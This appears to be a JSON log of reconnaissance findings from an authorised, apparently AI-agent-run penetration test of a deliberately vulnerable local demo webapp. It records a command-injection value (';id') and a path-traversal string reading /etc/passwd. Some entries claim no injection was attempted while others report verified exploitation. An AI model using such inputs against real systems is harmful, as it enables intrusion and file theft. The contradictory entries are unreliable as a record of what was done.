+		"detail": "Three query parameters accept externally controlled input and were only exercised with the application's own documented values (q=Welcome, file=welcome.txt, host=127.0.0.1):\n- /search?q= -\u003e the value is matched against note text and rendered into an HTML list; a search backend of unknown type (SQL/JSON/substring) plus HTML concatenation are both plausible. Candidate classes: SQLi, reflected/stored XSS.\n- /download?file= -\u003e returns file content with Content-Type: application/octet-stream; no allowlist/normalization behavior observed from a single benign request. Candidate class: path traversal / arbitrary file read.\n- /ping?host= -\u003e returns the host string as text/plain (10 bytes for 127.0.0.1). The route name implies shelling out to ping; candidate class: OS command injection.\nNone of these were probed with any injection payload — that is exploitation and belongs to the exploiter/reproducer role. No vulnerability is claimed here.",
+		"kind": "hypothesis",
+		"confidence": "observed",
+		"evidence": "GET /search?q=Welcome -\u003e 200 HTML list \"Welcome: This is a demo note.\"; GET /download?file=welcome.txt -\u003e 200 application/octet-stream 48 bytes; GET /ping?host=127.0.0.1 -\u003e 200 text/plain body \"127.0.0.1\"\n\nAll three parameters are now validated by executed reproductions (this session): /ping?host= -\u003e OS command execution, `;id` returns uid=65534(nobody) (fnd_1daed55f verified); /download?file= -\u003e arbitrary file read, ../../../../etc/passwd returns 839 bytes (fnd_269dca93 verified); /search?q= -\u003e SQL injection, error-based + boolean + UNION data access (fnd_0240baab verified). All three test runs exit code 0 against http://127.0.0.1:18080.",
+		"tags": [
+			"attack-surface",
+			"handoff",
+			"unvalidated"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:42",
+		"updated_at": "2026-12-14 20:12:18",
+		"confirmed_at": "2026-12-14 20:12:18",
+		"confirmed_by": "Nikola Proofix"
+	},
+	{
+		"id": "fct_794ed874",
+		"summary": "Scope boundary and non-destructive method constraints observed during the engagement.",
+		"detail": "Scope was respected: only TCP 127.0.0.1:18080 was actively contacted. Port discovery beyond 18080 was deliberately not performed (masscan/naabu port sweeps were not run) because the task restricts active testing to port 18080. External hosts were contacted only for passive CVE intelligence (vulnx API). Destructive/noisy actions avoided: no POST to /comment (would write application state), no credential guessing against /login (only one empty-field request), no injection payloads into /search, /download or /ping, no fuzzing beyond two small curated wordlists at \u003c=20 req/s.",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "ffuf invoked with -rate 20/-rate 15 and -t 3/-t 4; 36 + 31 total path probes across the whole session",
+		"tags": [
+			"scope",
+			"constraint",
+			"roe"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:42",
+		"updated_at": "2026-12-14 19:56:42",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_9430186a",
+		"summary": "vulnx could not map any CVE to the observed Python 3.12.13 build; no version-pinned CVE is claimed.",
+		"detail": "vulnx queries run:\n- \"vulnx search -p cpython\" -\u003e \"No results found\" (no CPython product mapping available).\n- \"vulnx search -p python --vendor python\" -\u003e 152 hits, e.g. CVE-2026-15308 (html.parser.HTMLParser DoS, CVSS 7.5), CVE-2026-4360 (tarfile), CVE-2026-0864 (configparser), CVE-2026-3087 (shutil.unpack_archive path traversal, CVSS 7.5), CVE-2026-54981 (VS Code Python extension, unrelated).\nThe query API does not expose a version-range filter, so none of these could be pinned to the observed 3.12.13 build. The results are stdlib-module specific (tarfile, configparser, shutil.unpack_archive, html.parser) and no evidence was gathered that this app uses those modules. No CVE is claimed against the target on this basis.",
+		"kind": "negative",
+		"confidence": "inferred",
+		"evidence": "vulnx search -p python --vendor python -\u003e \"Showing 5 of 152 total results\"; vulnx search -p cpython -\u003e \"No results found for query: cpython\"",
+		"tags": [
+			"vulnx",
+			"cve",
+			"negative"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:42",
+		"updated_at": "2026-12-14 19:56:42",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_fa08b007",
+		"summary": "Tooling limitations encountered in this sandbox and the workarounds used.",
+		"detail": "- The execution sandbox rewrites CLI argument values containing \"://\" sequences into sandbox paths. Passing \"-H 'Origin: http://example.invalid'\" to curl/httpx came through as \"-H ./Origin: http:/example.invalid\", silently dropping the header and producing an empty httpx output file. Workaround: send raw requests over a PTY nc session (used for the CORS check).\n- httpx \"-path \u003cfile\u003e\" does NOT expand a wordlist file; it probed the literal string \"./work/recon-threat/wordlists/metadata.txt\" as a path (404). ffuf -w is the correct tool for path discovery here.\n- curl and httpx cannot write to /dev/null (sandbox path escape error); all output must target sandbox-relative paths.\n- nmap required -sT --privileged to run (raw sockets unavailable); -sV reported the custom service as \"unknown\"/unrecognized.\n- All ffuf wordlists ended with a trailing newline, which produced one empty FUZZ entry that matched \"/\" (200, 1188 bytes) in both scans. That hit is the root document, not a discovered endpoint.",
+		"kind": "tooling",
+		"confidence": "observed",
+		"evidence": "httpx -u http://127.0.0.1:18080 -path ./work/recon-threat/wordlists/metadata.txt -\u003e url \"http://127.0.0.1:18080/./work/recon-threat/wordlists/metadata.txt\" status 404; shell nc raw request -\u003e 200 with no ACAO",
+		"tags": [
+			"tooling",
+			"sandbox",
+			"limitations"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:42",
+		"updated_at": "2026-12-14 19:56:42",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_1724c8da",
+		"summary": "No security response headers on any endpoint; CORS headers absent (Origin header ignored, no ACAO reflected).",
+		"detail": "Response headers across root, /healthz, /search, /download, /ping, /login, 404 and 501 responses never include X-Content-Type-Options, X-Frame-Options, Content-Security-Policy, Referrer-Policy, Permissions-Policy or Strict-Transport-Security. Cross-origin behavior: a request with \"Origin: http://example.invalid\" (sent via raw nc, verified header delivered) returned 200 with no Access-Control-Allow-Origin header, so CORS is neither open nor configured.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "raw nc: GET / HTTP/1.1 + Host + Origin: http://example.invalid + Connection: close -\u003e \"HTTP/1.0 200 OK / Server / Date / Content-Type / Content-Length\" only, no ACAO and no security headers",
+		"asset_ids": [
+			"ast_82660a3b"
+		],
+		"tags": [
+			"headers",
+			"cors",
+			"security-headers"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:36",
+		"updated_at": "2026-12-14 19:56:36",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_4a39dfbf",
+		"summary": "Target self-declares as an intentionally vulnerable demo webapp (scope/context fact).",
+		"detail": "The root page states \"This is an intentionally insecure demo target. Find and exploit the bugs.\" Combined with the server name \"exocomp-demo-webapp/1.0\" this indicates a deliberately vulnerable training/demo target, not production software. Observations here should be interpreted accordingly; the security-header/banner gaps are expected of a demo harness.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "root.body.txt: \u003ch1\u003eDamn Vulnerable Webapp\u003c/h1\u003e\u003cp\u003eThis is an intentionally insecure demo target. Find and exploit the bugs.\u003c/p\u003e",
+		"tags": [
+			"scope",
+			"context"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:36",
+		"updated_at": "2026-12-14 19:56:36",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_515530f7",
+		"summary": "State-changing POST forms (/comment, /login) carry no anti-CSRF token and the app issues no session cookie.",
+		"detail": "Both forms POST to /comment and /login respectively. Neither form contains any hidden token/hidden input field; only author+body and username+password. No session cookie is issued on the login attempt, so no session-bound token mechanism is visible. Not exploited further and no cross-site request was attempted; purely a markup/header observation. Real-world relevance depends on whether the app ever holds authenticated state (currently no Set-Cookie was observed).",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "POST /login (username=\u0026password=[REDACTED] -\u003e HTTP/1.0 200, headers contain no Set-Cookie; root body: \u003cform method=\"post\" action=\"/comment\"\u003e\u003cinput name=\"author\"\u003e\u003ctextarea name=\"body\"\u003e\u003c/textarea\u003e\u003c/form\u003e and \u003cform method=\"post\" action=\"/login\"\u003e\u003cinput name=\"username\"\u003e\u003cinput name=\"password\" type=\"password\"\u003e\u003c/form\u003e",
+		"asset_ids": [
+			"ast_82660a3b",
+			"ast_4b8c338d"
+		],
+		"tags": [
+			"forms",
+			"csrf",
+			"session"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:36",
+		"updated_at": "2026-12-14 19:56:36",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_6234a430",
+		"summary": "Endpoint surface enumerated: /, /healthz, /search, /download, /ping, /login, /comment. No metadata files (.git, .env, robots.txt, sitemap.xml, favicon) exposed.",
+		"detail": "ffuf metadata wordlist (36 entries, 20 req/s) discovered exactly one unlinked endpoint: /healthz -\u003e 200 \"ok\" (Content-Length 3, text/plain). A second targeted wordlist (31 app/config guesses: /app.py, /main.py, /server.py, /requirements.txt, /Dockerfile, /.gitignore, /api/*, /backup, /admin, /logs, etc.) returned no additional 200/3xx/4xx hits. /robots.txt -\u003e 404 \"not found\", /favicon.ico -\u003e 404, /.env -\u003e 404, /.git/HEAD -\u003e 404, /sitemap.xml -\u003e 404.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "ffuf: \"healthz [Status: 200, Size: 3, Words: 1, Lines: 2]\"; all other wordlist entries 404 with body \"not found\" (10 bytes)",
+		"asset_ids": [
+			"ast_6e15dc60"
+		],
+		"tags": [
+			"enumeration",
+			"ffuf"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:36",
+		"updated_at": "2026-12-14 19:56:36",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_214e5255",
+		"summary": "No TLS listener on 127.0.0.1:18080 — HTTPS handshake fails and nmap TLS scripts find no certificate or ciphers.",
+		"detail": "tlsx returned no results; nmap scripts ssl-cert and ssl-enum-ciphers produced no output on the open port; curl https://127.0.0.1:18080/ failed the TLS handshake; fingerprintx reported \"tls\": false, \"protocol\": \"http\". The service speaks plaintext HTTP only on this port.",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "nmap -sT -p 18080 --script ssl-cert,ssl-enum-ciphers 127.0.0.1 -\u003e \"18080/tcp open unknown\" with no script output; fingerprintx -\u003e {\"protocol\":\"http\",\"tls\":false}",
+		"asset_ids": [
+			"ast_29988cb9",
+			"ast_ee2c99b9"
+		],
+		"tags": [
+			"tls",
+			"negative",
+			"cleartext"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:31",
+		"updated_at": "2026-12-14 19:56:31",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_32f92113",
+		"summary": "Only GET and POST are implemented; HEAD/OPTIONS/PUT/DELETE/TRACE return 501 from the stdlib error handler.",
+		"detail": "GET / = 200, POST /comment = documented, POST /login = 200. HEAD, OPTIONS, PUT, DELETE, TRACE all returned 501 with stdlib error page. This is consistent with a handler that only defines do_GET and do_POST. No Allow header is returned on the 501 responses, so methods cannot be negotiated. Note: missing HEAD support is a deviation from HTTP/1.1 (RFC 9110 requires HEAD).",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -X OPTIONS/PUT/DELETE/TRACE -w '%{http_code}' -\u003e 501 each; curl -I -\u003e HEAD=501; GET /login -\u003e 404, GET /comment -\u003e 404",
+		"asset_ids": [
+			"ast_ee2c99b9"
+		],
+		"tags": [
+			"http-methods"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:31",
+		"updated_at": "2026-12-14 19:56:31",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_4a6c5229",
+		"summary": "Web server is Python stdlib http.server (BaseHTTPRequestHandler); no framework identified.",
+		"detail": "Evidence chain: (1) Server header value \"exocomp-demo-webapp/1.0 Python/3.12.13\" follows http.server's \"Server: \u003cserver_version\u003e \u003csys_version\u003e\" layout; (2) 400/501 error bodies use the exact stdlib send_error() template (\"Error response\", \"Error code:\", \"Message:\", \"Error code explanation:\"); (3) 501 message text \"Unsupported method ('OPTIONS')\" is BaseHTTPRequestHandler's; (4) responses are HTTP/1.0 (BaseHTTPRequestHandler default protocol_version) even when the request is HTTP/1.1. Conclusion: a single-file style Python http.server app, not a WSGI/ASGI framework.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "nmap SF-Port18080-TCP%r(HTTPOptions,23B,\"HTTP/1\\.0\\x20501\\x20Unsupported\\x20method\\x20\\('OPTIONS'\\)...\u003cp\u003eError\\x20code:\\x20501\u003c/p\u003e\u003cp\u003eMessage:\\x20Unsupported\\x20method\\x20\\('OPTIONS'\\).\u003c/p\u003e\")",
+		"asset_ids": [
+			"ast_556dc4cc"
+		],
+		"tags": [
+			"fingerprint",
+			"webserver"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:31",
+		"updated_at": "2026-12-14 19:56:31",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_b7f73e9e",
+		"summary": "Target serves a custom Python stdlib http.server app over cleartext HTTP/1.0 (no framework, no TLS).",
+		"detail": "Every response observed (nmap SF fingerprint, curl, httpx, fingerprintx, raw nc) contained only: Server, Date, Content-Type, Content-Length. Error responses add Connection: close. No X-Powered-By, no Set-Cookie, no Access-Control-Allow-Origin, and no framework-specific headers (no Werkzeug/Flask, no Django, no Express).",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "HTTP/1.0 200 OK | Server: exocomp-demo-webapp/1.0 Python/3.12.13 | Date: Mon, 14 Dec 2026 18:54:14 GMT | Content-Type: text/html; charset=utf-8 | Content-Length: 1188",
+		"asset_ids": [
+			"ast_29988cb9",
+			"ast_ee2c99b9"
+		],
+		"tags": [
+			"http",
+			"fingerprint",
+			"cleartext"
+		],
+		"source": "Carmen Threnasen",
+		"created_at": "2026-12-14 19:56:31",
+		"updated_at": "2026-12-14 19:56:31",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_f0a305ad",
+		"summary": "Success criterion: validated findings with evidence and report deliverable",
+		"detail": "Success criteria are all vulnerabilities found, each with executed evidence, and reproduced/validated where possible, then exported as a report under ./work/reports.",
+		"kind": "scope",
+		"confidence": "inferred",
+		"evidence": "Derived from humans.Choose selection of full pentest option.",
+		"tags": [
+			"scope",
+			"success-criteria"
+		],
+		"source": "Peanut Hamper",
+		"created_at": "2026-12-14 19:53:01",
+		"updated_at": "2026-12-14 19:53:01",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_733bb6df",
+		"summary": "RoE constraints: PoC-only, non-destructive, no persistence/DoS/data destruction; unauthenticated start",
+		"detail": "Rules of engagement derived from human confirmation: proof-of-concept only, no destructive actions, no persistence, no DoS, no data destruction. Testing begins unauthenticated; if authenticated coverage is needed I will ask the human for test accounts.",
+		"kind": "constraint",
+		"confidence": "inferred",
+		"tags": [
+			"roe",
+			"constraint"
+		],
+		"source": "Peanut Hamper",
+		"created_at": "2026-12-14 19:53:00",
+		"updated_at": "2026-12-14 19:53:00",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_bfe03319",
+		"summary": "Scope: single target http://127.0.0.1:18080, full pentest with minimal non-destructive PoC exploitation",
+		"detail": "Human confirmed full pentest engagement against http://127.0.0.1:18080 with goal \"find all the vulnerabilities\". Target is a local loopback service (likely deliberately vulnerable app).",
+		"kind": "scope",
+		"confidence": "observed",
+		"evidence": "humans.Choose answer: \"Full pentest: recon + vuln discovery + validated PoCs (minimal non-destructive exploitation)\"; humans.Ask answer: \"Let's find all the vulnerabilities!\"",
+		"tags": [
+			"scope",
+			"roe"
+		],
+		"source": "Peanut Hamper",
+		"created_at": "2026-12-14 19:53:00",
+		"updated_at": "2026-12-14 19:53:00",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_3c3b7876",
+		"summary": "Engagement complete: report exported to ./work/reports/pentest-report-127.0.0.1-18080.md (14 findings; DEMO_FLAG captured)",
+		"detail": "Final findings report generated via findings.Report and exported via findings.Export. 14 findings total: 10 verified (1 critical, 4 high, 2 medium, 2 low, 1 info), 1 candidate (stored XSS, unverified due to no-write RoE), 3 false positives. Objective secret captured: DEMO_FLAG=EXOCOMP{webapp_path_traversal} via unauthenticated path traversal and SQL injection.",
+		"kind": "scope",
+		"confidence": "observed",
+		"evidence": "findings.Export type=report path=./work/reports/pentest-report-127.0.0.1-18080.md sha256=9a45893f90843467ebe3a51c0c4fdb7502f923ae06d38a60e4ac34a77c58e6ca size=52731 content_type=text/markdown",
+		"tags": [
+			"deliverable",
+			"report"
+		],
+		"source": "Peanut Hamper",
+		"created_at": "2026-12-14 20:16:08",
+		"updated_at": "2026-12-14 20:16:08",
+		"confirmed_at": "0001-01-01 00:00:00"
+	}
+]
